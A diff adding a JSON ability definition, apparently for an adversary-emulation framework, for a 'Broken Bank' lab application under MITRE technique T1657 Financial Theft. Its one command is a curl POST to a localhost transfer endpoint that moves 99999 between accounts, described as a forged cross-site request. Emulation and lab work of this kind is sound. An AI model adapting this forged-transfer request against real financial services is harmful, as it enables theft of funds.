@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "e47ca029-7718-41de-b446-b7f5faf41303",
+    "tactic":  "impact",
+    "technique_name":  "Financial Theft",
+    "technique_id":  "T1657",
+    "name":  "BB-CSRFTransfer",
+    "description":  "Forge cross-site request to transfer funds between bank accounts without user interaction [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s -X POST http://localhost:8888/transfer -d \u0027from=1\u0026to=9999\u0026amount=99999\u0027",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "impact"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
